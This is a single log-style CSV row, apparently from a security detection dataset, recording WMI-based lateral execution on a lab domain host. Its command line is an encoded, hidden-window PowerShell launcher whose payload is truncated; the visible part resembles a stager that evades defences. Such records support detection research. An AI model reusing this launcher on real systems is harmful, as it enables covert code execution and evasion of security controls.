+a6ee7ddbe842ff32,wmi_exec_method,WmiPrvSE Spawned A Process,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAcwBJAG8ATgBUAEEAQgBsAGUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AQQBqAG8AcgAgAC0AZwBFACAAMwApAHsAJAA0ADMAZABlADIAPQBbAHIAZQBGAF0ALgBBAHMAcwBFAG0AYgBMAFkALgBHAEUAdABUAHkAcABFACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZ,THESHIRE\pgustavo,WORKSTATION6.theshire.local
